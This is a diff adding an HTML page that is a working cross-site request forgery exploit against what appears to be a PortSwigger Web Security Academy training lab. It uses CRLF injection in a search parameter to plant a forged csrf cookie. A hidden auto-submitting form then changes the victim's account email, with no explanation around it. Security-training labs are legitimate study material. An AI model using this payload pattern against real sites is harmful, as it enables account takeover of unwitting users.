@@ -1,0 +1,24 @@
+<html>
+    <body>
+        <h1> Hello World!</h1>
+        <iframe style="display:none;" name="csrf-iframe"></iframe>
+        <form action="https://0a72009f030a28b28020084200d500a6.web-security-academy.net/my-account/change-email" method="POST" target="csrf-iframe">
+            <input type="hidden" name="email" value="test5@test.ca">
+            <input type="hidden" name="csrf" value="fake">
+        </form>
+
+        <script>
+            // Wait for the image to load and set the cookie via CRLF injection
+            var img = document.createElement('img');
+            img.style.display = 'none';
+            img.onerror = function() {
+                // Give the cookie time to be set, then submit
+                setTimeout(function() {
+                    document.forms[0].submit();
+                }, 500);
+            };
+            img.src = 'https://0a72009f030a28b28020084200d500a6.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrf=fake%3b%20SameSite=None';
+            document.body.appendChild(img);
+        </script>
+    </body>
+</html>
